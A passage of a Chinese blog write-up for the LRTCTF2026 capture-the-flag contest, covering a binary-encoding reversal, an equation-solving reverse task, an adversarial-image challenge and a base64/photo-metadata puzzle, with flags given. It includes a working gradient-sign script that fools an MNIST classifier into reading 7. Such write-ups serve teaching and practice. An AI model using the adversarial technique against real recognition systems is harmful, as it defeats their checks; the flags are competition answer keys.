class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">left</span>(<span class="params">x, d</span>):</span><br><span class="line">    x = right(x, <span class="built_in">len</span>(x) - d)</span><br><span class="line">    <span class="keyword">return</span> x[::-<span class="number">1</span>]</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">encode</span>(<span class="params">plain</span>):</span><br><span class="line">    d = <span class="number">24</span></span><br><span class="line">    x = up(plain)</span><br><span class="line">    x = right(x, d)</span><br><span class="line">    x = down(x)</span><br><span class="line">    x = left(x, d)</span><br><span class="line">    <span class="keyword">return</span> x</span><br><span class="line"></span><br><span class="line"><span class="comment"># def decode(encoded_flag):</span></span><br><span class="line"><span class="comment">#     d = 24</span></span><br><span class="line"><span class="comment">#     x = encoded_flag</span></span><br><span class="line"><span class="comment">#     x = x[::-1]  # undo reverse in left</span></span><br><span class="line"><span class="comment">#     x = right(x, d)  # undo right(x, len-d) in left</span></span><br><span class="line"><span class="comment">#     x = down(x)  # undo down</span></span><br><span class="line"><span class="comment">#     x = right(x, len(x) - d)  # undo right(x, d)</span></span><br><span class="line"><span class="comment">#     result = &#x27;&#x27;</span></span><br><span class="line"><span class="comment">#     for i in range(0, len(x), 8):</span></span><br><span class="line"><span class="comment">#         result += chr(int(x[i:i + 8], 2) &gt;&gt; 1)</span></span><br><span class="line"><span class="comment">#     return result</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    encoded_flag = <span class="string">&quot;101000001010110010100100101111001000111010110100100110101000010010111100101101001111001010010000110011001110100010011100111010001101100011100100&quot;</span></span><br><span class="line">    <span class="built_in">print</span>(decode(encoded_flag))</span><br></pre></td></tr></table></figure></div>
+
+<p>具体怎么写呢，无非就是逆向过来，将 flag 按照 encode 的反向顺序解码，从 left-download-right-up 对应过来则是从 right-up-left-down，关键脚本如下</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">def</span> <span class="title function_">decode</span>(<span class="params">encoded_flag</span>):</span><br><span class="line">    d = <span class="number">24</span></span><br><span class="line">    x = encoded_flag</span><br><span class="line">    x = x[::-<span class="number">1</span>]  <span class="comment"># undo reverse in left</span></span><br><span class="line">    x = right(x, d)  <span class="comment"># undo right(x, len-d) in left</span></span><br><span class="line">    x = down(x)  <span class="comment"># undo down</span></span><br><span class="line">    x = right(x, <span class="built_in">len</span>(x) - d)  <span class="comment"># undo right(x, d)</span></span><br><span class="line">    result = <span class="string">&#x27;&#x27;</span></span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>, <span class="built_in">len</span>(x), <span class="number">8</span>):</span><br><span class="line">        result += <span class="built_in">chr</span>(<span class="built_in">int</span>(x[i:i + <span class="number">8</span>], <span class="number">2</span>) &gt;&gt; <span class="number">1</span>)</span><br><span class="line">    <span class="keyword">return</span> result</span><br></pre></td></tr></table></figure></div>
+
+<h3 id="FLAG-10"><a href="#FLAG-10" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>lrtctf{XiaoSiGame}</code></p>
+<h2 id="数学高手-reverse"><a href="#数学高手-reverse" class="headerlink" title="数学高手(reverse)"></a>数学高手(reverse)</h2><h3 id="操作内容-11"><a href="#操作内容-11" class="headerlink" title="操作内容"></a>操作内容</h3><p>将附件用 IDA 打开，发现关键源代码</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-20.png"
+                     
+                ></p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-21.png"
+                     
+                ></p>
+<p>由于我不主攻逆向，所以把字节码给了网页版 deepseak 分析得到解方程核心逻辑的代码形式</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> (strlen(<span class="built_in">input</span>) != <span class="number">22</span>) &#123; puts(<span class="string">&quot;Wrong length!&quot;</span>); <span class="keyword">return</span> <span class="number">1</span>; &#125;</span><br><span class="line"><span class="keyword">for</span> (i = <span class="number">0</span>; i &lt; <span class="number">11</span>; i++) &#123;</span><br><span class="line">    x = <span class="built_in">input</span>[<span class="number">2</span>*i];      // movsx</span><br><span class="line">    y = <span class="built_in">input</span>[<span class="number">2</span>*i+<span class="number">1</span>];    // movsx</span><br><span class="line">    <span class="keyword">if</span> (x + y != A[i]) &#123; printf(<span class="string">&quot;Error in chunk %d!...&quot;</span>, i); <span class="keyword">return</span> <span class="number">1</span>; &#125;</span><br><span class="line">    <span class="keyword">if</span> (x - y != B[i]) &#123; printf(<span class="string">&quot;Error in chunk %d!...&quot;</span>, i); <span class="keyword">return</span> <span class="number">1</span>; &#125;</span><br><span class="line">&#125;</span><br><span class="line">puts(<span class="string">&quot;Equations solved! Submit your flag!&quot;</span>);</span><br></pre></td></tr></table></figure></div>
+
+<p>且有</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">A[<span class="number">11</span>] = &#123;<span class="number">0xDE</span>,<span class="number">0xD7</span>,<span class="number">0xDA</span>,<span class="number">0xF2</span>,<span class="number">0xD1</span>,<span class="number">0xD2</span>,<span class="number">0xD2</span>,<span class="number">0xCB</span>,<span class="number">0xE6</span>,<span class="number">0xD7</span>,<span class="number">0xE3</span>&#125;;</span><br><span class="line">B[<span class="number">11</span>] = &#123;-<span class="number">6</span>, <span class="number">0x11</span>, <span class="number">0x0E</span>, <span class="number">4</span>, -<span class="number">7</span>, -<span class="number">12</span>, <span class="number">8</span>, -<span class="number">13</span>, -<span class="number">2</span>, -<span class="number">17</span>, -<span class="number">23</span>&#125;;</span><br><span class="line">x + y = A[i]</span><br><span class="line">x - y = B[i]</span><br><span class="line">→ x = (A[i]+B[i])/<span class="number">2</span>,  y = (A[i]-B[i])/<span class="number">2</span></span><br></pre></td></tr></table></figure></div>
+
+<p>最后对着这个方程一个个还原得到 flag，只是顺序可能出了点问题手动改了一下就好</p>
+<table>
+<thead>
+<tr>
+<th>i</th>
+<th>A</th>
+<th>B</th>
+<th>x</th>
+<th>y</th>
+<th>字符</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>0</td>
+<td>222</td>
+<td>-6</td>
+<td>108</td>
+<td>114</td>
+<td><code>lr</code></td>
+</tr>
+<tr>
+<td>1</td>
+<td>215</td>
+<td>17</td>
+<td>116</td>
+<td>99</td>
+<td><code>tc</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>218</td>
+<td>14</td>
+<td>116</td>
+<td>102</td>
+<td><code>tf</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>242</td>
+<td>4</td>
+<td>123</td>
+<td>119</td>
+<td><code>{w</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>209</td>
+<td>-7</td>
+<td>101</td>
+<td>108</td>
+<td><code>el</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>210</td>
+<td>-12</td>
+<td>99</td>
+<td>111</td>
+<td><code>co</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>210</td>
+<td>8</td>
+<td>109</td>
+<td>101</td>
+<td><code>me</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>203</td>
+<td>-13</td>
+<td>95</td>
+<td>108</td>
+<td><code>_l</code></td>
+</tr>
+<tr>
+<td>8</td>
+<td>230</td>
+<td>-2</td>
+<td>114</td>
+<td>116</td>
+<td><code>rt</code></td>
+</tr>
+<tr>
+<td>9</td>
+<td>215</td>
+<td>-17</td>
+<td>99</td>
+<td>116</td>
+<td><code>ct</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>227</td>
+<td>-23</td>
+<td>102</td>
+<td>125</td>
+<td><code>f}</code></td>
+</tr>
+</tbody></table>
+<h3 id="FLAG-11"><a href="#FLAG-11" class="headerlink" title="FLAG"></a>FLAG</h3><p>得到<code>**lrtctf{welcome_lrtctf}**</code></p>
+<h2 id="Lap酱的门禁"><a href="#Lap酱的门禁" class="headerlink" title="Lap酱的门禁"></a>Lap酱的门禁</h2><h3 id="操作内容-12"><a href="#操作内容-12" class="headerlink" title="操作内容"></a>操作内容</h3><p>题目要求识别出 7 且，像素最大差值不能超过 0.35，这是很明显的对抗样本题目，需要我们上传特定的图片让他识别出 7</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-22.png"
+                     
+                ></p>
+<p>但是直接画个 7 绝对是不行的，所以我们只能想办法用其他的方式。看过附件之后大概了解<code>model.py</code>写明模型结构，<code>model.pt</code>写明权重，<code>sample.png</code>则是基准图</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-23.png"
+                     
+                ></p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> torch</span><br><span class="line"><span class="keyword">import</span> torch.nn <span class="keyword">as</span> nn</span><br><span class="line"><span class="keyword">import</span> torch.nn.functional <span class="keyword">as</span> F</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">Net</span>(nn.Module):</span><br><span class="line">    <span class="string">&quot;&quot;&quot;MNIST 数字分类 CNN（28x28 灰度，10 类）&quot;&quot;&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="built_in">super</span>().__init__()</span><br><span class="line">        <span class="variable language_">self</span>.conv1 = nn.Conv2d(<span class="number">1</span>, <span class="number">16</span>, <span class="number">3</span>, padding=<span class="number">1</span>)</span><br><span class="line">        <span class="variable language_">self</span>.conv2 = nn.Conv2d(<span class="number">16</span>, <span class="number">32</span>, <span class="number">3</span>, padding=<span class="number">1</span>)</span><br><span class="line">        <span class="variable language_">self</span>.pool = nn.MaxPool2d(<span class="number">2</span>)</span><br><span class="line">        <span class="variable language_">self</span>.fc = nn.Linear(<span class="number">32</span> * <span class="number">7</span> * <span class="number">7</span>, <span class="number">10</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">forward</span>(<span class="params">self, x</span>):</span><br><span class="line">        x = <span class="variable language_">self</span>.pool(F.relu(<span class="variable language_">self</span>.conv1(x)))</span><br><span class="line">        x = <span class="variable language_">self</span>.pool(F.relu(<span class="variable language_">self</span>.conv2(x)))</span><br><span class="line">        x = x.view(x.size(<span class="number">0</span>), -<span class="number">1</span>)</span><br><span class="line">        <span class="keyword">return</span> <span class="variable language_">self</span>.fc(x)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">load_model</span>(<span class="params">path=<span class="string">&quot;model.pt&quot;</span></span>):</span><br><span class="line">    <span class="string">&quot;&quot;&quot;加载权重；state_dict 形式，weights_only 安全&quot;&quot;&quot;</span></span><br><span class="line">    model = Net()</span><br><span class="line">    model.load_state_dict(torch.load(path, map_location=<span class="string">&quot;cpu&quot;</span>))</span><br><span class="line">    model.<span class="built_in">eval</span>()</span><br><span class="line">    <span class="keyword">return</span> model</span><br></pre></td></tr></table></figure></div>
+
+<p>我这里自己先试了一下处理基准图，但是上传上去发现确实不行，只能通过其他手段了</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-24.png"
+                     
+                ><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-25.png"
+                     
+                ></p>
+<p>在这里我们用 torch 工具</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">export PY=python          <span class="comment"># 换成装了 torch 的那个</span></span><br><span class="line">$PY -c <span class="string">&quot;import torch; print(torch.__version__)&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>先用基准图测试</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">$PY -c <span class="string">&quot;</span></span><br><span class="line"><span class="string">import torch, numpy as np</span></span><br><span class="line"><span class="string">from PIL import Image</span></span><br><span class="line"><span class="string">from model import Net</span></span><br><span class="line"><span class="string">m = Net(); m.load_state_dict(torch.load(&#x27;model.pt&#x27;, map_location=&#x27;cpu&#x27;)); m.eval()</span></span><br><span class="line"><span class="string">x = torch.tensor(np.array(Image.open(&#x27;sample.png&#x27;).convert(&#x27;L&#x27;)), dtype=torch.float32).view(1,1,28,28)/255</span></span><br><span class="line"><span class="string">print(m(x))</span></span><br><span class="line"><span class="string">print(&#x27;pred =&#x27;, m(x).argmax().item())</span></span><br><span class="line"><span class="string">&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>得到</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">tensor([[-<span class="number">12.9718</span>,  -<span class="number">9.0771</span>,  -<span class="number">2.3143</span>,  <span class="number">16.5433</span>, -<span class="number">24.5485</span>,  -<span class="number">5.6496</span>, -<span class="number">15.4424</span>,</span><br><span class="line">         -<span class="number">11.2862</span>,  -<span class="number">3.4721</span>,  -<span class="number">0.9234</span>]], grad_fn=&lt;AddmmBackward0&gt;)</span><br><span class="line">pred = <span class="number">3</span></span><br></pre></td></tr></table></figure></div>
+
+<ol>
+<li>模型输出 <strong>10 个分数</strong>，不是直接输出标签。<code>argmax</code> 才是答案。</li>
+<li>预处理是 <code>pixel/255</code>，没有别的归一化</li>
+</ol>
+<p>这里差不多需要我们将 16.5433 变化成-11.2862</p>
+<p>尝试先改 0.30 的步长</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">$PY -c <span class="string">&quot;</span></span><br><span class="line"><span class="string">import torch, numpy as np</span></span><br><span class="line"><span class="string">from PIL import Image</span></span><br><span class="line"><span class="string">from model import Net</span></span><br><span class="line"><span class="string">m = Net(); m.load_state_dict(torch.load(&#x27;model.pt&#x27;, map_location=&#x27;cpu&#x27;)); m.eval()</span></span><br><span class="line"><span class="string">x0 = torch.tensor(np.array(Image.open(&#x27;sample.png&#x27;).convert(&#x27;L&#x27;)), dtype=torch.float32).view(1,1,28,28)/255</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">x = x0.clone().requires_grad_(True)</span></span><br><span class="line"><span class="string">l = m(x)[0]; o = l.clone(); o[7] = -1e9</span></span><br><span class="line"><span class="string">g, = torch.autograd.grad(l[7]-o.max(), x)</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">adv = x.detach() + 0.30*g.sign()</span></span><br><span class="line"><span class="string">adv = torch.max(torch.min(adv, x0+0.30), x0-0.30).clamp(0, 1)</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">p = m(adv).softmax(1)[0]</span></span><br><span class="line"><span class="string">print(&#x27;pred =&#x27;, p.argmax().item(), &#x27; p7 = %.4f&#x27; % p[7].item(), &#x27; linf = %.2f&#x27; % (adv-x0).abs().max().item())</span></span><br><span class="line"><span class="string">&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>最终经过多次测试用了 0.302 的步长，</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><span class="line">$PY -c <span class="string">&quot;</span></span><br><span class="line"><span class="string">import torch, numpy as np</span></span><br><span class="line"><span class="string">from PIL import Image</span></span><br><span class="line"><span class="string">from model import Net</span></span><br><span class="line"><span class="string">m = Net(); m.load_state_dict(torch.load(&#x27;model.pt&#x27;, map_location=&#x27;cpu&#x27;)); m.eval()</span></span><br><span class="line"><span class="string">x0 = torch.tensor(np.array(Image.open(&#x27;sample.png&#x27;).convert(&#x27;L&#x27;)), dtype=torch.float32).view(1,1,28,28)/255</span></span><br><span class="line"><span class="string">x = x0.clone()</span></span><br><span class="line"><span class="string">for _ in range(60):</span></span><br><span class="line"><span class="string">    x.requires_grad_(True)</span></span><br><span class="line"><span class="string">    l = m(x)[0]; o = l.clone(); o[7] = -1e9</span></span><br><span class="line"><span class="string">    g, = torch.autograd.grad(l[7]-o.max(), x)</span></span><br><span class="line"><span class="string">    x = x.detach() + 0.01*g.sign()</span></span><br><span class="line"><span class="string">    x = torch.max(torch.min(x, x0+0.30), x0-0.30).clamp(0, 1)</span></span><br><span class="line"><span class="string">Image.fromarray((x[0,0]*255).round().byte().numpy()).save(&#x27;adv.png&#x27;)</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">back = torch.tensor(np.array(Image.open(&#x27;adv.png&#x27;).convert(&#x27;L&#x27;)), dtype=torch.float32).view(1,1,28,28)/255</span></span><br><span class="line"><span class="string">p = m(back).softmax(1)[0]</span></span><br><span class="line"><span class="string">print(&#x27;回读后 pred =&#x27;, p.argmax().item(), &#x27; p7 = %.4f&#x27; % p[7].item())</span></span><br><span class="line"><span class="string">print(&#x27;最大像素差 =&#x27;, int((back-x0).abs().max().item()*255), &#x27;/255 = %.3f&#x27; % (back-x0).abs().max().item())</span></span><br><span class="line"><span class="string">&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">回读后 pred = 7  p7 = 0.9994</span><br><span class="line">最大像素差 = 77 /255 = 0.302</span><br></pre></td></tr></table></figure></div>
+
+<p>最终得到 adv.png</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-26.png"
+                     
+                ></p>
+<p>上传即可</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-27.png"
+                     
+                ><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-28.png"
+                     
+                ></p>
+<h3 id="FLAG-12"><a href="#FLAG-12" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>**lrtctf{d5d9db01-14e3-4d56-b9db-6c5dfc89baf8}**</code></p>
+<h2 id="LAP酱的旅行日记Ⅱ"><a href="#LAP酱的旅行日记Ⅱ" class="headerlink" title="LAP酱的旅行日记Ⅱ"></a>LAP酱的旅行日记Ⅱ</h2><h3 id="操作内容-13"><a href="#操作内容-13" class="headerlink" title="操作内容"></a>操作内容</h3><p>先查看属性，知道拍摄日期为 2026&#x2F;8&#x2F;23_1042</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-29.png"
+                     
+                ></p>
+<p>可以知道现在是上午 10 点 42 分</p>
+<p>然后分别对 base64 解码得到</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">fromliaoninghuludao		ZnJvbWxpYW9uaW5naHVsdWRhbw==</span><br><span class="line">totianjing				dG90aWFuamluZw==</span><br><span class="line">fake shooting time		ZmFrZSBzaG9vdGluZyB0aW1l</span><br><span class="line">correctdat				Y29ycmVjdGRhdGU=</span><br><span class="line">time_0911				dGltZV8wOTEx</span><br></pre></td></tr></table></figure></div>
+
+<h3 id="FLAG-13"><a href="#FLAG-13" class="headerlink" title="FLAG"></a>FLAG</h3><p>最后得到 flag 如下lrtctf{辽宁葫芦岛_天津_2026&#x2F;8&#x2F;23_0911}</p>
+
+		</div>
+
+		
+		<div class="post-copyright-info w-full my-8 px-2 sm:px-6 md:px-8">
+			<div class="article-copyright-info-container">
+    <ul>
+        <li><strong>标题:</strong> LRTCTF2026部分WP</li>
+        <li><strong>作者:</strong> kivvs</li>
+        <li><strong>创建于
+                :</strong> 2026-11-08 18:08:39</li>
+        
+            <li>
+                <strong>更新于
+                    :</strong> 2026-11-08 18:09:47
+            </li>
+        
+        <li>
+            <strong>链接:</strong> https://kivvs.github.io/2026/11/08/LRTCTF2026部分WP/
+        </li>
+        <li>
+            <strong>
+                版权声明:
+            </strong>
+            
+
+            
+                本文章采用 <a class="license" target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0">CC BY-NC-SA 4.0</a> 进行许可。
+            
+        </li>
+    </ul>
+</div>
+
+		</div>
+		
+
+		
+		<ul class="post-tags-box text-lg mt-1.5 flex-wrap justify-center flex md:hidden">
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/WP/">#WP</a>&nbsp;
+			</li>
+			
+		</ul>
+		
+
+		
+
+		
+		<div class="article-nav my-8 flex justify-between items-center px-2 sm:px-6 md:px-8">
+			
+			
+			<div class="article-next border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+				<a class="next" rel="next" href="/2026/10/21/SQL%E9%A2%84%E7%BC%96%E8%AF%91/">
+					<span class="title flex justify-center items-center">
+						<span class="post-nav-title-item truncate max-w-48">SQL预编译</span>
+						<span class="post-nav-item">下一篇</span>
+					</span>
+					<span class="right arrow-icon flex justify-center items-center">
+						<i class="fa-solid fa-chevron-right"></i>
+					</span>
+				</a>
+			</div>
+			
+		</div>
+		
+
+
+		
+		<div class="comment-container px-2 sm:px-6 md:px-8 pb-8">
+			<div class="comments-container mt-10 w-full ">
+    <div id="comment-anchor" class="w-full h-2.5"></div>
+    <div class="comment-area-title w-full my-1.5 md:my-2.5 text-xl md:text-3xl font-bold">
+        评论
+    </div>
+    
+
+        
+            
+    <div id="giscus-container"></div>
+    <script data-swup-reload-script defer>
+        (function() {
+            const containerId = "giscus-container";
+            const mapping = "pathname";
+            const lang = "zh-CN";
+            const inputPosition = "bottom";
+            const reactionsEnabled = "1" === "1";
+            const emitMetadata = "1" === "1";
+            const strict = "0" === "1";
+            const loading = "lazy";
+
+            const getTerm = () => {
+                if (mapping === "pathname") return location.pathname;
+                if (mapping === "url") return location.href;
+                if (mapping === "title") return document.title;
+                if (mapping === "og:title") {
+                    const ogTitle = document.querySelector("meta[property='og:title']");
+                    return ogTitle?.content || document.title;
+                }
+                return "";
+            };
+
+            const sendUpdate = () => {
+                const iframe = document.querySelector("iframe.giscus-frame");
+                if (!iframe) {
+                    return;
+                }
+
+                const setConfig = {
+                    theme: "preferred_color_scheme",
+                    lang,
+                    inputPosition,
+                    reactionsEnabled,
+                    emitMetadata,
+                    strict,
+                };
+
+                if (mapping !== "number") {
+                    const term = getTerm();
+                    if (term) {
+                        setConfig.term = term;
+                    }
+                }
+
+                iframe.contentWindow.postMessage(
+                    { giscus: { setConfig } },
+                    "https://giscus.app",
+                );
+            };
+
+            const loadGiscus = () => {
+                const container = document.getElementById(containerId);
+                if (!container) {
+                    return;
+                }
+
+                const iframe = container.querySelector("iframe.giscus-frame");
+                if (iframe) {
+                    sendUpdate();
+                    return;
+                }
+
+                if (container.dataset.giscusInit === "true") {
+                    return;
+                }
+
+                const giscusConfig = {
+                    src: "https://giscus.app/client.js",
+                    "data-repo": "kivvs/kivvs.github.io",
+                    "data-repo-id": "R_kgDOT3J6Jg",
+                    "data-category": "Announcements",
+                    "data-category-id": "DIC_kwDOT3J6Js4DDSMc",
+                    "data-mapping": mapping,
+                    "data-strict": "0",
+                    "data-reactions-enabled": "1",
+                    "data-emit-metadata": "1",
+                    "data-theme": "preferred_color_scheme",
+                    "data-lang": lang,
+                    "data-input-position": inputPosition,
+                    "data-loading": loading,
+                    crossorigin: "anonymous",
+                    async: true,
+                };
+
+                const giscusScript = document.createElement("script");
+                for (const key in giscusConfig) {
+                    giscusScript.setAttribute(key, giscusConfig[key]);
+                }
+                container.appendChild(giscusScript);
+                container.dataset.giscusInit = "true";
+            };
+
+            const runGiscus = () => {
+                const container = document.getElementById(containerId);
+                if (!container) {
+                    return;
+                }
+
+                if (container.querySelector("iframe.giscus-frame")) {
+                    sendUpdate();
+                    return;
+                }
+
+                loadGiscus();
+            };
+
+            runGiscus();
+        })();
+    </script>
+
+
+        
+    
+</div>
+
+		</div>
+		
+	</div>
+
+	
+	<div class="toc-content-container">
+		<div class="post-toc-wrap">
+	<div class="post-toc">
+		<div class="toc-title">目录</div>
+		<div class="page-title">LRTCTF2026部分WP</div>
+		<ol class="nav"><li class="nav-item nav-level-1"><a class="nav-link" href="#%E9%98%9F%E4%BC%8D%E4%BF%A1%E6%81%AF"><span class="nav-text">队伍信息</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%A7%A3%E9%A2%98%E6%83%85%E5%86%B5"><span class="nav-text">解题情况</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%A7%A3%E9%A2%98%E8%BF%87%E7%A8%8B"><span class="nav-text">解题过程</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#girl"><span class="nav-text">girl</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%93%8D%E4%BD%9C%E5%86%85%E5%AE%B9"><span class="nav-text">操作内容</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#FLAG"><span class="nav-text">FLAG</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#USB"><span class="nav-text">USB</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%93%8D%E4%BD%9C%E5%86%85%E5%AE%B9-1"><span class="nav-text">操作内容</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#FLAG-1"><span class="nav-text">FLAG</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%90%AC%E9%9F%B3"><span class="nav-text">听音</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%93%8D%E4%BD%9C%E5%86%85%E5%AE%B9-2"><span class="nav-text">操作内容</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#FLAG-2"><span class="nav-text">FLAG</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E7%AD%BE%E5%88%B0%E9%A2%98"><span class="nav-text">签到题</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%93%8D%E4%BD%9C%E5%86%85%E5%AE%B9-3"><span class="nav-text">操作内容</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#FLAG-3"><span class="nav-text">FLAG</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E9%97%AE%E5%8D%B7"><span class="nav-text">问卷</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a 